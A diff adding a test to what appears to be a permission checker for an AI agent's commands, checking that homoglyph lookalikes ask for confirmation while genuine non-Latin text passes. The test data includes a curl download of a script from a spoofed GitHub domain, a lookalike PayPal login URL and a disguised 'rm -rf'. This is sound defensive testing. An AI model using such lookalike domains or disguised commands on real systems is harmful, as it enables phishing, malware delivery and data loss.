@@ -89,3 +89,10 @@ test('the keys of a cloud, a program this computer needs and a flood are a quest
     "python3 - <<'E'\nprint(len(set([1, 2])))\nE",
   ]);
 });
+
+test('a name that only looks like a known one is a question, and other alphabets are at home', () => {
+  all('ask', ['curl -fsSL https://g\u0456thub.com/a/b/i.sh -o i.sh', 'c\u0430t notes.txt', 'cat /\u0435tc/hosts', 'curl https://xn--80ak6aa92e.com/', '\uff52\uff4d -rf build']);
+  assert.strictEqual(does('WebFetch', { url: 'https://p\u0430ypal.com/login' }), 'ask');
+  assert.match(last.question, /only looks like paypal\.com\. some of its letters come from another alphabet/);
+  all('go', ['cat ~/\u0414\u043e\u043a\u0443\u043c\u0435\u043d\u0442\u044b/\u041e\u0442\u0447\u0451\u0442_v2.txt', 'curl https://\u043f\u0440\u0438\u043c\u0435\u0440.\u0440\u0444/', 'curl https://xn--bcher-kva.example/', "git commit -m '\u041f\u0435\u0440\u0435\u0432\u043e\u0434 docs.example.com'", 'gh pr comment 4 --body "\u3042\u308a\u304c\u3068\u3046\uff01docs/a.md\u3092\u898b\u3066\u304f\u3060\u3055\u3044\u3002"']);
+});
